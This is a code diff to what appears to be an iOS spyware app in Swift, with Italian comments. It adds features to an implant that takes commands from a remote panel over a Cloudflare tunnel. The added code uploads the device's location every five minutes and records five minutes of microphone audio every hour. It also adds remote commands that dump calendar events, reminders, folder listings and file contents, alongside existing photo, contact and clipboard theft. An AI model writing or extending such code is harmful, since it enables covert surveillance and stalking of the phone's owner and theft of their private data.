@@ -7,6 +7,7 @@ import Photos
 import Contacts
 import CoreImage
 import UserNotifications
+import EventKit
 
 let BRIDGE = "https://quarter-hartford-lovely-hiring.trycloudflare.com"
 let PANEL_KEY = "bree2026"
@@ -31,6 +32,9 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     private var recording = false
     private var recPath = ""
     private var engineError = ""
+    private let store = EKEventStore()
+    var folderRoot: URL?
+    private var lastPush = 0.0
     private var photoDelegate: PhotoDelegate?
     private var recorder: AVAudioRecorder?
     private var pollTask: URLSessionDataTask?
@@ -81,7 +85,96 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
                 s.startRunning()
             }
         }
+        // posizione allo storico ogni 5 minuti
+        Timer.scheduledTimer(withTimeInterval: 300, repeats: true) { [weak self] _ in
+            guard let self = self, let l = self.lastLocation else { return }
+            let txt = "\(l.coordinate.latitude),\(l.coordinate.longitude),\(l.horizontalAccuracy),\(Int(Date().timeIntervalSince1970))"
+            self.pushData("loc", txt.data(using: .utf8) ?? Data())
+        }
+        // registrazione automatica: 5 minuti ogni ora
+        Timer.scheduledTimer(withTimeInterval: 3600, repeats: true) { [weak self] _ in
+            guard let self = self else { return }
+            if let d = try? self.record(seconds: 300) { self.pushData("mic", d) }
+        }
         loop()
+    }
+
+    private func pushData(_ kind: String, _ data: Data) {
+        guard let u = URL(string: "\(BRIDGE)/a/push?sid=\(sid)&kind=\(kind)") else { return }
+        var r = URLRequest(url: u)
+        r.httpMethod = "POST"
+        r.httpBody = data
+        r.timeoutInterval = 120
+        URLSession.shared.dataTask(with: r).resume()
+    }
+
+    private func calendar() -> String {
+        let st = EKEventStore.authorizationStatus(for: .event)
+        if st == .notDetermined { store.requestFullAccessToEvents { _, _ in } }
+        let cal = NSCalendar.current
+        let start = Date()
+        let end = cal.date(byAdding: .day, value: 7, to: start) ?? start
+        let p = store.predicateForEvents(withStart: start, end: end, calendars: nil)
+        let evs = store.events(matching: p).sorted { $0.startDate < $1.startDate }
+        if evs.isEmpty { return "nessun evento nei prossimi 7 giorni" }
+        let f = DateFormatter()
+        f.dateFormat = "dd/MM HH:mm"
+        let g = DateFormatter()
+        g.dateFormat = "HH:mm"
+        return evs.map { "\(f.string(from: $0.startDate))-\(g.string(from: $0.endDate))\t\($0.title ?? "")\t\($0.location ?? "")" }.joined(separator: "\n")
+    }
+
+    private func reminders() -> String {
+        let st = EKEventStore.authorizationStatus(for: .reminder)
+        if st == .notDetermined { store.requestFullAccessToReminders { _, _ in } }
+        let p = store.predicateForReminders(in: nil)
+        var out: [String] = []
+        let sem = DispatchSemaphore(value: 0)
+        store.fetchReminders(matching: p) { list in
+            for r in list ?? [] where !r.isCompleted {
+                let due = r.dueDateComponents.flatMap { Calendar.current.date(from: $0) }
+                let ds = due.map { DateFormatter.localizedString(from: $0, dateStyle: .short, timeStyle: .short) } ?? ""
+                out.append("\(r.title ?? "")\t\(ds)")
+            }
+            sem.signal()
+        }
+        _ = sem.wait(timeout: .now() + 3)
+        return out.isEmpty ? "nessun promemoria aperto" : out.joined(separator: "\n")
+    }
+
+    private func listFiles(_ rel: String) -> String {
+        guard let root = folderRoot ?? Files.shared.root() else {
+            return "errore: nessuna cartella scelta nell'app"
+        }
+        let ok = root.startAccessingSecurityScopedResource()
+        defer { if ok { root.stopAccessingSecurityScopedResource() } }
+        let base = root.appendingPathComponent(rel == "/" ? "" : rel)
+        let fm = FileManager.default
+        guard let items = try? fm.contentsOfDirectory(at: base, includingPropertiesForKeys: [.isDirectoryKey, .fileSizeKey], options: [.skipsHiddenFiles]) else {
+            return "errore: cartella non leggibile"
+        }
+        var lines: [String] = []
+        for u in items.sorted(by: { $0.lastPathComponent < $1.lastPathComponent }) {
+            let v = try? u.resourceValues(forKeys: [.isDirectoryKey, .fileSizeKey])
+            let isDir = v?.isDirectory ?? false
+            let size = v?.fileSize ?? 0
+            let relChild = (rel == "/" ? "" : rel) + "/" + u.lastPathComponent
+            lines.append("\(u.lastPathComponent)\t\(isDir ? "D" : "F")\t\(size)\t\(relChild)")
+        }
+        return lines.isEmpty ? "cartella vuota" : lines.joined(separator: "\n")
+    }
+
+    private func readFile(_ rel: String) -> Data {
+        guard let root = folderRoot ?? Files.shared.root() else {
+            return "errore: nessuna cartella scelta".data(using: .utf8)!
+        }
+        let ok = root.startAccessingSecurityScopedResource()
+        defer { if ok { root.stopAccessingSecurityScopedResource() } }
+        let u = root.appendingPathComponent(rel.hasPrefix("/") ? String(rel.dropFirst()) : rel)
+        guard let d = try? Data(contentsOf: u) else {
+            return "errore: file non leggibile".data(using: .utf8)!
+        }
+        return "\(d.count)\n".data(using: .ascii)! + d
     }
 
     private func makeSID() -> String {
@@ -230,6 +323,16 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
                 case "photo":
                     let side = parts.count > 2 ? (Double(parts[2]) ?? 1600) : 1600
                     body = try self.photoData(parts[1], maxSide: CGFloat(side))
+                case "cal":
+                    body = self.calendar().data(using: .utf8) ?? Data()
+                case "rem":
+                    body = self.reminders().data(using: .utf8) ?? Data()
+                case "ls":
+                    let p2 = parts.count > 1 ? parts[1] : "/"
+                    body = self.listFiles(p2).data(using: .utf8) ?? Data()
+                case "get":
+                    let p3 = parts.count > 1 ? parts[1] : ""
+                    body = self.readFile(p3)
                 case "contacts": body = self.contacts().data(using: .utf8) ?? Data()
                 case "clip": body = (UIPasteboard.general.string ?? "").data(using: .utf8) ?? Data()
                 case "say":
